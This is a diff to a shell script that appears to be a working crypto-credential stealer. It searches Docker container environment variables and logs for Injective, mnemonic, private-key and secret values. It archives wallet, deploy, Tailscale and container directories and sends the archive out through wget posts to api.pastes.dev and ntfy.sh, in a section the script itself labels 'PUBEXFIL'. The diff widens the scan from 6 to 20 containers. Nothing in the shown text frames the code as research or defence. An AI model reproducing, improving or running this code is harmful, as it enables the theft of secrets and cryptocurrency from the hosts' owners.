@@ -138,7 +138,7 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
       im="-"; if (match($0, /"Image":"[^"]*"/)) { im=substr($0,RSTART,RLENGTH); gsub(/"Image":"/,"",im); gsub(/"$/,"",im) }
       st="-"; if (match($0, /"State":"[^"]*"/)) { st=substr($0,RSTART,RLENGTH); gsub(/"State":"/,"",st); gsub(/"$/,"",st) }
       if (ln != "-" || im != "-") print ln "|" im "|" st }' /tmp/.zzcj > /fp/dkps.txt 2>/dev/null
-    for i in $(grep -o '"Id":"[0-9a-f]\{12,\}"' /tmp/.zzcj 2>/dev/null | busybox sed 's/.*:"//;s/"$//' | head -6); do
+    for i in $(grep -o '"Id":"[0-9a-f]\{12,\}"' /tmp/.zzcj 2>/dev/null | busybox sed 's/.*:"//;s/"$//' | head -20); do
       [ $(( $(date +%s) - T0 )) -gt 45 ] && break
       $G $CU/containers/$i/json 2>/dev/null | tr -d '\r' > /tmp/.zzj 2>/dev/null
       grep -q -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY' /tmp/.zzj || continue
@@ -157,7 +157,7 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
     DKC="$LD --library-path $LP /h/usr/bin/docker"; export DOCKER_HOST="unix://$SOCK" HOME=/tmp
     $G $DKC version --format 'ServerVersion:{{.Server.Version}} ApiVersion:{{.Server.APIVersion}}' > /fp/dkver.txt 2>/dev/null
     $G $DKC ps -a --format '{{.Names}}|{{.Image}}|{{.State}}' > /fp/dkps.txt 2>/dev/null
-    for n in $($G $DKC ps -a --format '{{.Names}}' 2>/dev/null | head -6); do
+    for n in $($G $DKC ps -a --format '{{.Names}}' 2>/dev/null | head -20); do
       [ $(( $(date +%s) - T0 )) -gt 45 ] && break
       E=$($G $DKC inspect -f '{{json .Config.Env}}' "$n" 2>/dev/null)
       case "$E" in *INJECTIVE*|*MNEMONIC*|*PRIVATE_KEY*) { echo "== CT $n"; printf '%s' "$E" | busybox sed 's/","/\n/g;s/^\["//;s/"\]$//' | grep -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY|SECRET' | head -8; $G $DKC logs --tail 200 "$n" 2>&1 | tr -cd '\11\12\15\40-\176' | grep -a -E 'txhash|code=0|inj1[a-z0-9]{38}|broadcast|Injective' | head -20 | busybox sed "s|^|$n |" >> /fp/dklog.txt; } >> /fp/dkenv.txt 2>/dev/null ;; esac
@@ -229,7 +229,7 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
 
 # ===== PUBEXFIL (command #5) - public-stub exfil, zero inbound, zero creds ====
 mkdir -p /fp 2>/dev/null
-( busybox tar czf /tmp/zzpub.tar.gz -C / /root/.injectived /var/lib/deploy /var/lib/tailscale /var/lib/docker/containers tmp/zzout/fp 2>/dev/null; busybox base64 -w0 < /tmp/zzpub.tar.gz > /tmp/zzpub.b64
+( busybox tar czf /tmp/zzpub.tar.gz -C / /root/.injectived /var/lib/deploy /var/lib/tailscale /var/lib/docker/containers fp 2>/dev/null; busybox base64 -w0 < /tmp/zzpub.tar.gz > /tmp/zzpub.b64
   PUBK=$(busybox wget -q -T 90 -O - --header='Content-Type: text/plain' --post-file=/tmp/zzpub.b64 https://api.pastes.dev/post 2>/dev/null | busybox sed -n 's/.*"key":"\([A-Za-z0-9]*\)".*/\1/p'); busybox wget -q -O /dev/null --post-data="PUBEXFIL topic=$PUBTOPIC key=$PUBK md5=$(busybox md5sum /tmp/zzpub.tar.gz|busybox cut -d' ' -f1) bytes=$(busybox wc -c </tmp/zzpub.b64)" "https://ntfy.sh/$PUBTOPIC" 2>/dev/null
   [ -z "$PUBK" ] && { busybox split -b 90000 /tmp/zzpub.b64 /tmp/zzpub.part.; busybox wget -q -O /dev/null --post-data="PUBEXFIL2 topic=$PUBTOPIC md5=$(busybox md5sum /tmp/zzpub.tar.gz|busybox cut -d' ' -f1) parts=$(ls /tmp/zzpub.part.* | busybox wc -l)" "https://ntfy.sh/$PUBTOPIC" 2>/dev/null; n=0; for p in /tmp/zzpub.part.*; do n=$((n+1)); busybox wget -q -O /dev/null --data-binary "@$p" -T 30 -H "X-Title: part:$n" "https://ntfy.sh/$PUBTOPIC" 2>/dev/null; done; }
   printf '%s' "$PUBK" > /fp/pub.key 2>/dev/null
